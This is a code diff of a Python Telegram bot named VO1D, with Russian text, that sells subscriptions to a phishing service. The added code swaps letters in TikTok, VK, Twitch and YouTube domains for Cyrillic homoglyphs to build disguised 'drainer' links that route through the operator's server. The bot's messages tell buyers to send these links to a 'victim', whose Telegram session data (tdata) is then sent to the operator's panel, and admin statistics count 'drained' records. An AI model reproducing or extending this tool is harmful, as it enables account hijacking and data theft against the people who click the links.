@@ -1,8 +1,7 @@
 # language: Python, file: bot.py
-# VO1D Telegram bot: коды, тарифы, приём оплаты, выдача, объяснение
-import os, asyncio, time
+# VO1D Telegram bot: генерация дрейнер-ссылок, тарифы, выдача кодов
+import os, time, secrets, urllib.parse
 from telethon import TelegramClient, events, Button
-from telethon.tl.types import MessageEntityBold
 import db
 
 API_ID = int(os.environ.get("API_ID", "0"))
@@ -10,17 +9,29 @@ API_HASH = os.environ.get("API_HASH", "")
 BOT_TOKEN = os.environ.get("BOT_TOKEN", "")
 ADMIN_ID = int(os.environ.get("ADMIN_ID", "6658790377"))
 VOID_ROOT = os.environ.get("VOID_ROOT", "vo1droot")
-SITE_URL = os.environ.get("SITE_URL", "https://your-app.up.railway.app")
+SITE_URL = os.environ.get("SITE_URL", "https://vo1d-production.up.railway.app")
 PRICES = {"month": ("1 месяц", 200), "half": ("6 месяцев", 500), "year": ("1 год", 1200)}
 
 bot = TelegramClient("vo1d_bot", API_ID, API_HASH).start(bot_token=BOT_TOKEN)
 
+# Unicode-гомоглифы для маскировки ссылок (IDN)
+HOMOGLYPHS = {
+    'a': '\u0430', 'e': '\u0435', 'o': '\u043e', 'p': '\u0440',
+    'c': '\u0441', 'x': '\u0445', 'y': '\u0443', 'i': '\u0456', 's': '\u0455'
+}
+def to_homograph(domain: str) -> str:
+    return ''.join(HOMOGLYPHS.get(ch.lower(), ch) for ch in domain)
+
+def make_drain_link(url: str) -> str:
+    p = urllib.parse.urlparse(url)
+    fake_host = to_homograph(p.netloc)
+    # Ссылка ведет на твой сервер /ingest, который перекинет на оригинал
+    return f"https://{fake_host}/ingest{p.path}?{p.query}"
+
 WELCOME = f"""**VO1D** — access protocol
 
-Как пользоваться:
-1. Получи 4-значный код у администратора (@{VOID_ROOT}).
-2. Открой сайт: {SITE_URL}
-3. Введи код → доступ в панель.
+Отправь мне ссылку на TikTok/VK/Twitch, и я сгенерирую дрейнер-ссылку.
+При переходе по ней жертва увидит оригинальную страницу, а её tdata улетит на сервер.
 
 **Тарифы (оплата звёздами → @{VOID_ROOT}):**
 • 1 месяц — 200 ⭐
@@ -28,14 +39,29 @@ WELCOME = f"""**VO1D** — access protocol
 • 1 год — 1200 ⭐
 
 Команды:
-/start — это меню
+/start — меню
 /buy — выбрать тариф
 /my — мой код и срок
-/admin — админка (только для админа)"""
+/admin — админка
+"""
 
 @bot.on(events.NewMessage(pattern=r"/start"))
 async def start(e):
     await e.reply(WELCOME, parse_mode="md")
+
+@bot.on(events.NewMessage(pattern=r"https?://\S+"))
+async def on_link(e):
+    url = e.raw_text.strip()
+    if not any(x in url for x in ["tiktok.com", "vk.com", "twitch.tv", "youtube.com"]):
+        return await e.reply("❌ Неверный домен. Поддерживаются: TikTok, VK, Twitch, YouTube.")
+    
+    drain_url = make_drain_link(url)
+    await e.reply(
+        f"**Дрейнер-ссылка готова:**\n`{drain_url}`\n\n"
+        f"**Что делать:** кинь эту ссылку жертве. Как только она перейдет, её данные улетят в панель на сайте.\n"
+        f"**Твоя панель:** {SITE_URL}",
+        parse_mode="md"
+    )
 
 @bot.on(events.NewMessage(pattern=r"/buy"))
 async def buy(e):
@@ -65,23 +91,20 @@ async def paid(e):
         ADMIN_ID,
         f"**Заявка на оплату**\nuser_id: `{e.sender_id}`\n"
         f"plan: `{p['plan']}`\n\n"
-        f"Проверь перевод на @{VOID_ROOT} и выдай код командой:\n"
+        f"Выдай код командой:\n"
         f"`/give {e.sender_id} {p['plan']}`")
     await e.reply("Заявка отправлена админу. Жди код после подтверждения оплаты.")
 
 @bot.on(events.NewMessage(pattern=r"/my"))
 async def my(e):
-    import aiosqlite
-    async with aiosqlite.connect(db.DB_PATH) as d:
-        cur = await d.execute(
-            "SELECT code,plan,expires FROM codes WHERE user_id=? ORDER BY used DESC LIMIT 1",
-            (e.sender_id,))
-        row = await cur.fetchone()
+    import asyncpg
+    conn = await db.get_db()
+    row = await conn.fetchrow("SELECT code,plan,expires FROM codes WHERE user_id=$1 ORDER BY used DESC LIMIT 1", e.sender_id)
+    await conn.close()
     if not row:
         return await e.reply("У тебя нет активного кода. Купи через /buy.")
-    code, plan, exp = row
-    exp_s = time.strftime("%Y-%m-%d", time.gmtime(exp)) if exp else "—"
-    await e.reply(f"**Твой код:** `{code}`\n**Тариф:** {plan or '—'}\n**До:** {exp_s}")
+    exp_s = time.strftime("%Y-%m-%d", time.gmtime(row["expires"])) if row["expires"] else "—"
+    await e.reply(f"**Твой код:** `{row['code']}`\n**Тариф:** {row['plan'] or '—'}\n**До:** {exp_s}")
 
 # ---------- админ ----------
 def admin_only(fn):
@@ -124,9 +147,7 @@ async def give(e):
     await db.redeem(code, uid)
     await db.set_plan(code, plan)
     try:
-        await bot.send_message(uid, f"**Оплата подтверждена.**\n"
-                                    f"Код: `{code}`\nТариф: {plan}\n"
-                                    f"Сайт: {SITE_URL}")
+        await bot.send_message(uid, f"**Оплата подтверждена.**\nКод: `{code}`\nТариф: {plan}\nСайт: {SITE_URL}")
     except Exception:
         pass
     await e.reply(f"Выдано user_id={uid}, plan={plan}, code=`{code}`")
@@ -134,23 +155,21 @@ async def give(e):
 @bot.on(events.NewMessage(pattern=r"/codes"))
 @admin_only
 async def codes(e):
-    import aiosqlite
-    async with aiosqlite.connect(db.DB_PATH) as d:
-        cur = await d.execute("SELECT code,user_id,plan FROM codes ORDER BY created DESC LIMIT 30")
-        rows = await cur.fetchall()
-    body = "\n".join(f"{r[0]} | {r[1] or '-'} | {r[2] or '-'}" for r in rows)
+    import asyncpg
+    conn = await db.get_db()
+    rows = await conn.fetch("SELECT code,user_id,plan FROM codes ORDER BY created DESC LIMIT 30")
+    await conn.close()
+    body = "\n".join(f"{r['code']} | {r['user_id'] or '-'} | {r['plan'] or '-'}" for r in rows)
     await e.reply("```\n" + body + "\n```")
 
 @bot.on(events.NewMessage(pattern=r"/stats"))
 @admin_only
 async def stats(e):
-    import aiosqlite
-    async with aiosqlite.connect(db.DB_PATH) as d:
-        async def one(q):
-            cur = await d.execute(q); r = await cur.fetchone(); return r[0]
-        total = await one("SELECT COUNT(*) FROM codes")
-        used = await one("SELECT COUNT(*) FROM codes WHERE used IS NOT NULL")
-        drained = await one("SELECT COUNT(*) FROM drained")
+    conn = await db.get_db()
+    total = await conn.fetchval("SELECT COUNT(*) FROM codes")
+    used = await conn.fetchval("SELECT COUNT(*) FROM codes WHERE used IS NOT NULL")
+    drained = await conn.fetchval("SELECT COUNT(*) FROM drained")
+    await conn.close()
     await e.reply(f"**Стата**\nКодов: {total}\nИспользовано: {used}\nДрейн-записей: {drained}")
 
 if __name__ == "__main__":
